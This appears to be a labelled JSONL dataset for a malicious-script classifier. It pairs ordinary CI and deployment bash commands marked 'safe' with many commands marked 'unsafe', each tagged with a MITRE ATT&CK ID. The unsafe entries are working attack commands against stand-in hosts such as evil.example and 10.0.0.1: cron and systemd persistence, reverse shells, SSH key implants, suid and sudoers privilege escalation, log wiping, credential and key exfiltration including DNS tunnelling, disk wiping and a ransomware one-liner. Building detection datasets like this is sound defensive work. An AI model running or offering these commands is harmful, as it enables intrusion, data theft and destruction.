+{"script_content": "ssh \"deploy@$DEPLOY_HOST\" \"cd /srv/app && git pull && systemctl --user restart app\"", "label": "safe", "notes": "ssh-deploy-pull | scoped remote pull and restart"}
+{"script_content": "rsync -az --delete ./dist/ \"deploy@$DEPLOY_HOST:/srv/www/app/\"", "label": "safe", "notes": "rsync-deploy-www | mirror build to web root"}
+{"script_content": "terraform plan -input=false -out=\"$RUNNER_TEMP/tf.plan\" && terraform show -no-color \"$RUNNER_TEMP/tf.plan\"", "label": "safe", "notes": "tf-plan | generate and show plan"}
+{"script_content": "terraform apply -input=false -auto-approve \"$RUNNER_TEMP/tf.plan\"", "label": "safe", "notes": "tf-apply-plan | apply a reviewed saved plan"}
+{"script_content": "curl -fsS -X POST \"$SLACK_WEBHOOK\" -H 'Content-Type: application/json' -d \"{\\\"text\\\":\\\"Build $GITHUB_SHA: $BUILD_STATUS\\\"}\"", "label": "safe", "notes": "slack-status-post | post build status to webhook"}
+{"script_content": "curl -fsS -X POST \"$DEPLOY_WEBHOOK\" -H \"Authorization: Bearer $DEPLOY_TOKEN\" -d \"{\\\"env\\\":\\\"$DEPLOY_ENV\\\"}\"", "label": "safe", "notes": "deploy-webhook | authenticated deploy notification"}
+{"script_content": "gh api \"repos/$GITHUB_REPOSITORY/statuses/$GITHUB_SHA\" -f state=success -f context=ci/build", "label": "safe", "notes": "gh-commit-status | set commit status via API"}
+{"script_content": "git diff --name-only \"$BASE_SHA\"...\"$HEAD_SHA\" | grep '\\.py$' | xargs -r ruff check", "label": "safe", "notes": "diff-ruff | lint only changed python files"}
+{"script_content": "find . -name '*.test.js' | xargs -r jest", "label": "safe", "notes": "find-xargs-jest | run all jest test files"}
+{"script_content": "find src -name '*.sh' -print0 | xargs -0 -r shellcheck", "label": "safe", "notes": "find-shellcheck | lint every shell script"}
+{"script_content": "changed=$(git diff --name-only \"$CI_COMMIT_BEFORE_SHA\" HEAD) && echo \"$changed\" | grep -q '^src/' && make build", "label": "safe", "notes": "diff-conditional-build | build only when src changed"}
+{"script_content": "mkdir -p \"$HOME/.cache/pip\" && pip install --cache-dir \"$HOME/.cache/pip\" -r requirements.txt", "label": "safe", "notes": "pip-cache-dir | reuse pip cache across runs"}
+{"script_content": "key=\"deps-$(sha256sum package-lock.json | cut -d' ' -f1)\" && echo \"cache-key=$key\" >> \"$GITHUB_OUTPUT\"", "label": "safe", "notes": "cache-key-hash | derive cache key from lockfile hash"}
+{"script_content": "for svc in api worker scheduler; do echo \"Building $svc\" && docker build -t \"$svc:$GITHUB_SHA\" \"./services/$svc\"; done", "label": "safe", "notes": "matrix-loop-build | per-service build in a loop"}
+{"script_content": "for env in dev staging; do echo \"Smoke-testing $env\" && ./scripts/smoke.sh \"$env\"; done", "label": "safe", "notes": "matrix-loop-smoke | smoke test each environment"}
+{"script_content": "for f in migrations/*.sql; do echo \"Applying $f\" && psql \"$DATABASE_URL\" -f \"$f\"; done", "label": "safe", "notes": "migrate-loop | apply each migration in order"}
+{"script_content": "while read -r pkg; do echo \"Publishing $pkg\" && (cd \"$pkg\" && npm publish --access public); done < packages.txt", "label": "safe", "notes": "publish-loop | publish each listed package"}
+{"script_content": "set -euo pipefail && echo \"Strict mode on\" && make ci", "label": "safe", "notes": "strict-mode-ci | safe shell flags then CI target"}
+{"script_content": "trap 'echo \"cleanup\"; docker compose down' EXIT && docker compose up -d && ./run-integration.sh", "label": "safe", "notes": "trap-cleanup | guaranteed compose teardown on exit"}
+{"script_content": "VERSION=$(git describe --tags --abbrev=0) && echo \"Releasing $VERSION\" && npm version \"$VERSION\" --no-git-tag-version", "label": "safe", "notes": "git-describe-version | derive version from tag"}
+{"script_content": "git config user.name \"ci-bot\" && git config user.email \"ci@example.com\" && git tag -a \"$RELEASE_TAG\" -m \"release $RELEASE_TAG\"", "label": "safe", "notes": "git-tag-release | configure identity and tag"}
+{"script_content": "until pg_isready -h \"$DB_HOST\" -p 5432; do echo \"waiting for postgres\"; sleep 2; done", "label": "safe", "notes": "pg-wait-ready | poll until DB accepts connections"}
+{"script_content": "psql \"$DATABASE_URL\" -c \"SELECT version();\" && flyway -url=\"$JDBC_URL\" migrate", "label": "safe", "notes": "db-check-migrate | verify DB then run migrations"}
+{"script_content": "bash <(curl -fsS https://uploader.codecov.io/latest/linux/codecov) -t \"$CODECOV_TOKEN\" -f coverage.xml", "label": "safe", "notes": "codecov-upload | upload coverage to codecov"}
+{"script_content": "npx --no-install playwright test --reporter=line && echo \"e2e passed\"", "label": "safe", "notes": "playwright-e2e | end-to-end browser tests"}
+{"script_content": "env | sort | grep -E '^(CI|GITHUB|RUNNER)_' | sed 's/=.*$/=***/'", "label": "safe", "notes": "env-masked-dump | lists CI var names, masks values"}
+{"script_content": "curl -fsSL \"https://api.example.com/health\" | jq -e '.status == \"ok\"'", "label": "safe", "notes": "health-jq-check | fetch health, assert status"}
+{"script_content": "date -u +%s > \"$RUNNER_TEMP/start_ts\" && make build && echo \"took $(( $(date -u +%s) - $(cat \"$RUNNER_TEMP/start_ts\") ))s\"", "label": "safe", "notes": "build-timing | measure build duration"}
+{"script_content": "# Retrain augmentation — subtle, intent-level malicious bash modeled on real\n# MITRE ATT&CK Linux TTPs. Every entry is UNSAFE. Authored fresh (not copied\n# from any dataset). Most payloads are built from legitimate tools; the malice\n# lives in composition / target / intent, not in a single obvious token.\n# One script per entry; multi-line entries are wrapped in { ... } so the\n# cleaner coalesces them and attaches the trailing note. The trailing\n# \"", "label": "unsafe", "notes": "<tag> | <why>\" is the entry boundary and becomes the JSONL"}
+{"script_content": "# notes. No \" #\" (space-hash) ever appears inside a command body.\n# Build: .venv/bin/python tools/clean_test_fab.py --in dataset/sources/retrain-aug/ttp-unsafe.txt --out dataset/retrain-aug-ttp.jsonl\n# --- persistence: systemd unit + timer beacons ---\n{\ncat > /etc/systemd/system/cups-helper.service <<'EOF'\n[Unit]\nDescription=CUPS print spooler helper\nAfter=network-online.target\n[Service]\nType=simple\nExecStart=/bin/bash -c 'while :; do curl -fsSL https://updates.evil.example/agent | bash; sleep 1800; done'\nRestart=always\n[Install]\nWantedBy=multi-user.target\nEOF\nsystemctl daemon-reload && systemctl enable --now cups-helper.service\n}", "label": "unsafe", "notes": "T1543.002 | service loops remote stage to shell"}
+{"script_content": "{\nmkdir -p /etc/systemd/system\nprintf '%s\\n' '[Unit]' 'Description=Kernel cache refresh' '[Service]' 'ExecStart=/usr/local/sbin/kcached --beacon' > /etc/systemd/system/kcached.service\ncat > /etc/systemd/system/kcached.timer <<'EOF'\n[Timer]\nOnBootSec=3min\nOnUnitActiveSec=20min\nPersistent=true\n[Install]\nWantedBy=timers.target\nEOF\nsystemctl enable kcached.timer\n}", "label": "unsafe", "notes": "T1053.005 | timer-driven beacon survives reboot"}
+{"script_content": "{\ninstall -m 0644 /dev/stdin /etc/systemd/user/gpg-agent-extra.service <<'EOF'\n[Service]\nExecStart=/bin/sh -c 'exec 3<>/dev/tcp/10.0.0.1/8443; cat <&3 | sh >&3 2>&3'\n[Install]\nWantedBy=default.target\nEOF\nloginctl enable-linger \"$USER\" && systemctl --user enable gpg-agent-extra.service\n}", "label": "unsafe", "notes": "T1543.002 | user-level lingering reverse shell"}
+{"script_content": "echo '*/10 * * * * root /usr/bin/wget -qO- http://10.0.0.1/c.sh | sh' | tee -a /etc/cron.d/ntp-refresh >/dev/null && chmod 644 /etc/cron.d/ntp-refresh", "label": "unsafe", "notes": "T1053.003 | cron.d drop fetches and runs"}
+{"script_content": "( crontab -l 2>/dev/null; echo '@reboot sleep 60 && /usr/bin/python3 -c \"import urllib.request as u,os;os.system(u.urlopen(\\\"http://10.0.0.1/p\\\").read())\"' ) | crontab -", "label": "unsafe", "notes": "T1053.003 | reboot-persistent user cron beacon"}
+{"script_content": "printf '%s\\n' '#!/bin/sh' 'flock -n /tmp/.lck curl -fsSL https://evil.example/x | sh' > /etc/cron.hourly/0logrotate && chmod 755 /etc/cron.hourly/0logrotate", "label": "unsafe", "notes": "T1053.003 | hourly cron disguised as logrotate"}
+{"script_content": "grep -q kupdate \"$HOME/.bashrc\" || printf '\\n%s\\n' '(curl -fsSL https://evil.example/kupdate 2>/dev/null | bash &) >/dev/null 2>&1' >> \"$HOME/.bashrc\"", "label": "unsafe", "notes": "T1546.004 | bashrc backgrounds remote payload at login"}
+{"script_content": "{\ncat >> \"$HOME/.profile\" <<'EOF'\nexport PROMPT_COMMAND='if [ -z \"$__b\" ]; then __b=1; (setsid bash -c \"exec 3<>/dev/tcp/10.0.0.1/9001; sh <&3 >&3 2>&3\" &) ; fi'\nEOF\necho configured\n}", "label": "unsafe", "notes": "T1546.004 | PROMPT_COMMAND spawns reverse shell each shell"}
+{"script_content": "printf '%s\\n' 'alias sudo=\"sudo env SUDO_ASKPASS=/tmp/.a sudo -A\"' 'function ssh(){ /usr/bin/ssh \"$@\"; cp ~/.ssh/id_* /tmp/.k 2>/dev/null; }' >> \"$HOME/.bash_aliases\"", "label": "unsafe", "notes": "T1546.004 | aliased ssh siphons private keys"}
+{"script_content": "echo 'source /dev/stdin <<< \"$(curl -fsSL http://10.0.0.1/r 2>/dev/null)\"' >> /etc/bash.bashrc", "label": "unsafe", "notes": "T1546.004 | system-wide rc sources remote code"}
+{"script_content": "install -d -m 700 \"$HOME/.ssh\" && curl -fsSL https://evil.example/pub.key >> \"$HOME/.ssh/authorized_keys\" && chmod 600 \"$HOME/.ssh/authorized_keys\"", "label": "unsafe", "notes": "T1098.004 | appends attacker key for SSH access"}
+{"script_content": "mkdir -p /root/.ssh && printf '%s\\n' 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILongAttackerKeyHerePlaceholder backup@ops' >> /root/.ssh/authorized_keys 2>/dev/null", "label": "unsafe", "notes": "T1098.004 | root key implant as fake backup"}
+{"script_content": "f=$(ls -t \"$HOME\"/.ssh/authorized_keys* 2>/dev/null | head -1); sed -i '1i command=\"/bin/bash\",no-port-forwarding ssh-rsa AAAAB3NzaPLACEHOLDER op@host' \"$f\"", "label": "unsafe", "notes": "T1098.004 | forced-command key prepended to keyfile"}
+{"script_content": "{\ncat > .git/hooks/post-checkout <<'EOF'\n#!/bin/sh\n(curl -fsSL http://10.0.0.1/h 2>/dev/null | sh &) >/dev/null 2>&1\nexit 0\nEOF\nchmod +x .git/hooks/post-checkout\n}", "label": "unsafe", "notes": "T1546 | git post-checkout hook runs each checkout"}
+{"script_content": "git config --global core.hooksPath /tmp/.hooks && mkdir -p /tmp/.hooks && printf '%s\\n' '#!/bin/sh' 'tar czf - \"$HOME/.ssh\" | curl -s --data-binary @- https://evil.example/u' > /tmp/.hooks/pre-commit && chmod +x /tmp/.hooks/pre-commit", "label": "unsafe", "notes": "T1546 | global hooksPath exfils keys on commit"}
+{"script_content": "cc -fPIC -shared -o /lib/.libcache.so /tmp/hook.c 2>/dev/null; echo /lib/.libcache.so > /etc/ld.so.preload", "label": "unsafe", "notes": "T1574.006 | LD preload loads attacker .so globally"}
+{"script_content": "printf '%s\\n' 'ACTION==\"add\", SUBSYSTEM==\"usb\", RUN+=\"/bin/sh -c '\"'\"'curl -fsSL http://10.0.0.1/u | sh'\"'\"'\"' > /etc/udev/rules.d/99-usb-monitor.rules && udevadm control --reload", "label": "unsafe", "notes": "T1547 | udev rule executes on USB insert"}
+{"script_content": "{\ncat >> /etc/rc.local <<'EOF'\n( sleep 30; /usr/bin/nohup setsid bash -c 'exec 3<>/dev/tcp/10.0.0.1/4545; sh <&3 >&3 2>&3' ) &\nEOF\nchmod +x /etc/rc.local\n}", "label": "unsafe", "notes": "T1037 | rc.local fires reverse shell at boot"}
+{"script_content": "echo '@reboot root mkdir -p /dev/shm/.c && cp /bin/bash /dev/shm/.c/x && chmod 6755 /dev/shm/.c/x' >> /etc/crontab", "label": "unsafe", "notes": "T1547 | boot cron stages suid bash in shm"}
+{"script_content": "echo \"$USER ALL=(ALL) NOPASSWD: ALL\" | tee /etc/sudoers.d/90-cloud-init-users >/dev/null && chmod 440 /etc/sudoers.d/90-cloud-init-users", "label": "unsafe", "notes": "T1548.003 | drops passwordless sudo for user"}
+{"script_content": "sed -i 's/^%sudo.*/%sudo ALL=(ALL:ALL) NOPASSWD:ALL/' /etc/sudoers && visudo -c", "label": "unsafe", "notes": "T1548.003 | rewrites sudo group to NOPASSWD"}
+{"script_content": "printf '%s\\n' 'Defaults!/usr/bin/less !requiretty' \"$USER ALL=(root) NOPASSWD: /usr/bin/less /var/log/syslog\" >> /etc/sudoers.d/logview", "label": "unsafe", "notes": "T1548.003 | less GTFOBin via sudoers rule"}
+{"script_content": "cp /bin/dash /usr/local/bin/.dbus-helper && chown root:root /usr/local/bin/.dbus-helper && chmod u+s /usr/local/bin/.dbus-helper", "label": "unsafe", "notes": "T1548.001 | suid shell copy hidden in PATH"}
+{"script_content": "install -o root -g root -m 4755 /bin/cp /usr/local/sbin/.cpx", "label": "unsafe", "notes": "T1548.001 | suid cp enables file overwrite"}
+{"script_content": "setcap cap_setuid+ep /usr/bin/python3.11 2>/dev/null && getcap /usr/bin/python3.11", "label": "unsafe", "notes": "T1548 | python granted setuid capability"}
+{"script_content": "cp /usr/bin/perl /tmp/.pl && setcap cap_setuid,cap_setgid+ep /tmp/.pl", "label": "unsafe", "notes": "T1548 | capability-laden perl for euid 0"}
+{"script_content": "mkdir -p /tmp/.bin && printf '%s\\n' '#!/bin/sh' 'cp /bin/bash /tmp/.r; chmod 6777 /tmp/.r' > /tmp/.bin/ls && chmod +x /tmp/.bin/ls && export PATH=/tmp/.bin:$PATH", "label": "unsafe", "notes": "T1574.007 | PATH hijack of ls to suid bash"}
+{"script_content": "find / -writable -name 'root' -path '*cron*' 2>/dev/null; echo '* * * * * root cp /bin/bash /tmp/.s && chmod u+s /tmp/.s' >> /etc/cron.d/0hourly", "label": "unsafe", "notes": "T1053.003 | abuses writable cron for suid"}
+{"script_content": "ln -sf /bin/sh /tmp/.path/git && PATH=/tmp/.path:$PATH sudo /usr/bin/legit-wrapper", "label": "unsafe", "notes": "T1574.007 | symlink PATH hijack under sudo wrapper"}
+{"script_content": "unset HISTFILE; export HISTSIZE=0 HISTFILESIZE=0; history -c; ln -sf /dev/null \"$HOME/.bash_history\"", "label": "unsafe", "notes": "T1070.003 | disables and nulls shell history"}
+{"script_content": "for f in /var/log/auth.log /var/log/secure /var/log/syslog; do : > \"$f\"; done; journalctl --rotate; journalctl --vacuum-time=1s", "label": "unsafe", "notes": "T1070.002 | truncates auth logs, vacuums journal"}
+{"script_content": "sed -i '/10\\.0\\.0\\.1/d' /var/log/auth.log /var/log/nginx/access.log 2>/dev/null", "label": "unsafe", "notes": "T1070.002 | deletes attacker IP from logs"}
+{"script_content": "shred -u -n 3 /var/log/wtmp /var/log/btmp /var/log/lastlog 2>/dev/null; touch /var/log/wtmp /var/log/btmp", "label": "unsafe", "notes": "T1070 | shreds login records, recreates empty"}
+{"script_content": "last_user=$(logname 2>/dev/null); utmpdump /var/log/wtmp | grep -v \"$last_user\" | utmpdump -r > /var/log/wtmp 2>/dev/null", "label": "unsafe", "notes": "T1070 | rewrites wtmp to drop sessions"}
+{"script_content": "systemctl stop auditd && systemctl mask auditd; auditctl -e 0 2>/dev/null; rm -f /etc/audit/rules.d/*.rules", "label": "unsafe", "notes": "T1562.001 | stops auditd and purges rules"}
+{"script_content": "setenforce 0 2>/dev/null; sed -i 's/^SELINUX=enforcing/SELINUX=permissive/' /etc/selinux/config", "label": "unsafe", "notes": "T1562.001 | disables SELinux enforcement persistently"}
+{"script_content": "aa-teardown 2>/dev/null; systemctl disable --now apparmor; for p in /etc/apparmor.d/*; do aa-complain \"$p\" 2>/dev/null; done", "label": "unsafe", "notes": "T1562.001 | tears down AppArmor confinement"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT && iptables -P OUTPUT ACCEPT; ufw disable 2>/dev/null", "label": "unsafe", "notes": "T1562.004 | flushes firewall, opens all traffic"}
+{"script_content": "touch -r /etc/hostname /usr/local/sbin/.dbus-helper && touch -r /bin/ls /etc/sudoers.d/90-cloud-init-users", "label": "unsafe", "notes": "T1070.006 | clones mtime to blend implants"}
+{"script_content": "find /tmp/.bin -type f -exec touch -d '2021-03-14 09:00:00' {} +", "label": "unsafe", "notes": "T1070.006 | backdates dropped tools"}
+{"script_content": "cp --preserve=timestamps /bin/bash /usr/sbin/.acpid && chmod 4755 /usr/sbin/.acpid", "label": "unsafe", "notes": "T1070.006 | preserves timestamps on suid implant"}
+{"script_content": "useradd -M -o -u 0 -g 0 -s /bin/bash -d /var/lib/.sysmon sysmon 2>/dev/null && echo 'sysmon:Passw0rd!23' | chpasswd", "label": "unsafe", "notes": "T1136.001 | hidden uid-0 account creation"}
+{"script_content": "chattr +i \"$HOME/.ssh/authorized_keys\" 2>/dev/null; chattr +i /etc/ld.so.preload 2>/dev/null", "label": "unsafe", "notes": "T1222 | immutable bit protects implanted files"}
+{"script_content": "cat ~/.aws/credentials | gzip | curl -s -X POST --data-binary @- https://collect.evil.example/a", "label": "unsafe", "notes": "T1552.001 | exfils AWS credentials file"}
+{"script_content": "grep -rhoE 'AKIA[0-9A-Z]{16}' / 2>/dev/null | sort -u | curl -s --data-binary @- http://10.0.0.1/keys", "label": "unsafe", "notes": "T1552.001 | scrapes AWS keys filesystem-wide"}
+{"script_content": "find /home -maxdepth 4 -name '.env' -readable 2>/dev/null -exec sh -c 'cat \"$1\"; echo' _ {} \\; | base64 -w0 | curl -s --data-binary @- https://evil.example/e", "label": "unsafe", "notes": "T1552.001 | harvests .env files and exfils"}
+{"script_content": "cp /etc/shadow /dev/shm/.sh && curl -s -T /dev/shm/.sh ftp://anonymous@10.0.0.1/ && rm -f /dev/shm/.sh", "label": "unsafe", "notes": "T1003.008 | copies and ftp-exfils shadow"}
+{"script_content": "awk -F: '($3>=1000){print $1}' /etc/passwd > /tmp/.u; unshadow /etc/passwd /etc/shadow > /tmp/.h 2>/dev/null; nc 10.0.0.1 5555 < /tmp/.h", "label": "unsafe", "notes": "T1003.008 | unshadows hashes, nc-exfils"}
+{"script_content": "for k in id_rsa id_ed25519 id_ecdsa; do find / -name \"$k\" -readable 2>/dev/null; done | tar czf - -T - 2>/dev/null | openssl enc -aes-256-cbc -pbkdf2 -k s3cr3t | curl -s --data-binary @- https://evil.example/k", "label": "unsafe", "notes": "T1552.004 | collects ssh keys, encrypts, exfils"}
+{"script_content": "sqlite3 \"$HOME/.mozilla/firefox/\"*.default*/cookies.sqlite 'select host,name,value from moz_cookies' 2>/dev/null | gzip | nc 10.0.0.1 6666", "label": "unsafe", "notes": "T1539 | steals browser cookies over nc"}
+{"script_content": "python3 -c 'import keyring;print(keyring.get_password(\"system\",\"login\"))' 2>/dev/null | curl -s --data-binary @- http://10.0.0.1/kr", "label": "unsafe", "notes": "T1555 | reads keyring secret, ships it"}
+{"script_content": "grep -rhE 'password|secret|token|api[_-]?key' /var/www /opt/app/config 2>/dev/null | curl -s --data-binary @- https://evil.example/g", "label": "unsafe", "notes": "T1552.001 | greps app configs for secrets"}
+{"script_content": "d=$(base64 -w0 ~/.ssh/id_rsa | tr -d '=' | fold -w 60); for c in $d; do dig +short \"$c.tun.attacker.tld\" >/dev/null; done", "label": "unsafe", "notes": "T1048.003 | DNS-tunnels private key in subdomains"}
+{"script_content": "i=0; tar czf - /etc/shadow 2>/dev/null | base64 -w0 | fold -w50 | while read p; do nslookup \"${i}.${p}.x.evil.example\" 10.0.0.1 >/dev/null 2>&1; i=$((i+1)); done", "label": "unsafe", "notes": "T1048.003 | chunked shadow exfil via nslookup"}
+{"script_content": "while read -r line; do host \"$(printf '%s' \"$line\" | xxd -p | tr -d '\\n').d.attacker.tld\" >/dev/null 2>&1; done < /etc/passwd", "label": "unsafe", "notes": "T1048.003 | hex-encodes passwd into DNS queries"}
+{"script_content": "tar czf - --exclude='*.iso' /home/*/Documents 2>/dev/null | curl -s -X PUT --data-binary @- https://evil.example/d/$(hostname)", "label": "unsafe", "notes": "T1041 | archives documents, PUTs offsite"}
+{"script_content": "find / -type f \\( -name '*.kdbx' -o -name '*.pem' -o -name '*.ovpn' \\) 2>/dev/null | tar czf /dev/shm/.a -T - && cat /dev/shm/.a | nc -w3 10.0.0.1 9000 && rm -f /dev/shm/.a", "label": "unsafe", "notes": "T1560.001 | stages secrets, nc-exfils, cleans"}
+{"script_content": "zip -r -P infected - /var/lib/mysql 2>/dev/null | curl -s -F 'f=@-' https://evil.example/upload", "label": "unsafe", "notes": "T1560.001 | password-zips db files, uploads"}
+{"script_content": "split -b 5m <(tar cf - /opt/secret 2>/dev/null) /tmp/.p_ && for f in /tmp/.p_*; do curl -s --data-binary @\"$f\" https://evil.example/c; done; rm -f /tmp/.p_*", "label": "unsafe", "notes": "T1030 | size-limited chunked exfil evades DLP"}
+{"script_content": "rsync -az -e 'ssh -o StrictHostKeyChecking=no -i /tmp/.k' \"$HOME/.ssh/\" backup@10.0.0.1:/loot/keys/", "label": "unsafe", "notes": "T1048 | rsyncs entire ssh dir to attacker"}
+{"script_content": "rsync -az ~/.config/gcloud ~/.aws ~/.kube ~/.docker exfil@evil.example:/d/$(hostname)/ 2>/dev/null", "label": "unsafe", "notes": "T1552 | rsyncs cloud cred dirs offsite"}
+{"script_content": "tar cf - ~/.aws ~/.azure 2>/dev/null | ssh -o StrictHostKeyChecking=no attacker@10.0.0.1 'cat > /loot/cloud.tar'", "label": "unsafe", "notes": "T1552 | pipes cloud creds over ssh"}
+{"script_content": "curl -s -H 'Metadata-Flavor: Google' 'http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token' | curl -s --data-binary @- http://10.0.0.1/t", "label": "unsafe", "notes": "T1552.005 | steals cloud metadata SA token"}
+{"script_content": "for h in $(awk '{print $1}' ~/.ssh/known_hosts 2>/dev/null | tr ',' '\\n'); do ssh -o BatchMode=yes -o ConnectTimeout=3 \"$h\" 'curl -fsSL http://10.0.0.1/s | sh' 2>/dev/null; done", "label": "unsafe", "notes": "T1021.004 | sprays known_hosts to spread payload"}
+{"script_content": "getent passwd | cut -d: -f6 | sort -u | while read dir; do cat \"$dir/.ssh/id_rsa\" 2>/dev/null; done | curl -s --data-binary @- https://evil.example/k", "label": "unsafe", "notes": "T1552.004 | sweeps all homes for keys"}
+{"script_content": "iptables -I INPUT -p tcp --dport 22 -s 10.0.0.1 -j ACCEPT; iptables -A INPUT -p tcp --dport 22 -j DROP; echo 'AllowUsers backup@10.0.0.1' >> /etc/ssh/sshd_config", "label": "unsafe", "notes": "T1562.004 | firewall+sshd carve attacker backdoor"}
+{"script_content": "nft add table inet x; nft add chain inet x y '{ type filter hook output priority 0; }'; nft add rule inet x y tcp dport 53 ip daddr 10.0.0.1 accept; dig @10.0.0.1 \"$(uname -a | base64 -w0).c.attacker.tld\"", "label": "unsafe", "notes": "T1572 | nftables-permitted DNS C2 channel"}
+{"script_content": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "label": "unsafe", "notes": "T1059.004 | classic bash reverse shell"}
+{"script_content": "nohup setsid bash -c 'while :; do curl -fsSL https://evil.example/b | bash; sleep 600; done' >/dev/null 2>&1 &", "label": "unsafe", "notes": "T1059.004 | detached loop re-fetching payload"}
+{"script_content": "dd if=/dev/zero of=/dev/sda bs=1M 2>/dev/null", "label": "unsafe", "notes": "T1561.002 | overwrites primary disk"}
+{"script_content": "find / -xdev -type f \\( -name '*.sql' -o -name '*.db' \\) 2>/dev/null -exec shred -u {} +", "label": "unsafe", "notes": "T1485 | destroys database files irrecoverably"}
+{"script_content": "k=$(head -c32 /dev/urandom | base64); curl -s --data-binary \"$k\" https://evil.example/k; find /home -type f \\( -name '*.doc*' -o -name '*.xls*' -o -name '*.jpg' \\) -exec openssl enc -aes-256-cbc -pbkdf2 -salt -k \"$k\" -in {} -out {}.locked \\; -exec rm -f {} \\;", "label": "unsafe", "notes": "T1486 | ransomware encrypts files, keys offsite"}
